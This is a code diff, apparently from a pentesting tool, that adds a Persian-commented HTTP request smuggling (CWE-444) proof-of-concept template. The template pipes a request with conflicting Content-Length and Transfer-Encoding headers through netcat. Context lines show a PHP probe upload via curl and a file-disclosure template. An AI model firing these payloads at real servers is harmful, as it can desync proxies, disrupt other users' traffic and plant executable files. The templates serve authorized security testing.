@@ -147,6 +147,14 @@ curl -s -F "file=@probe.php" "{target}"
 # ۳) اگر مسیر برگشت، آن را GET کنید
 curl -s "{target}/uploads/probe.php"
 """,
+    "CWE-444": """# PoC — HTTP Request Smuggling (CWE-444)
+# هدف: {target}
+# هشدار: فقط روی محیط آزمایشگاهی/مجاز اجرا کنید؛ می‌تواند درخواست کاربران دیگر را مختل کند.
+
+# با netcat یک درخواست با هدرهای متناقض و بلافاصله یک درخواست عادی بفرستید:
+printf 'POST / HTTP/1.1\r\nHost: HOST\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 6\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\nX' | nc -q 2 HOST 80
+# اگر پاسخ دوم (یا timeout) متعلق به پیشوند قاچو بود، زنجیره‌ی پروکسی desync دارد.
+""",
     "CWE-538": """# PoC — افشای فایل حساس
 # هدف: {target}
 # هشدار: فقط روی نمونه مجاز اجرا کنید.
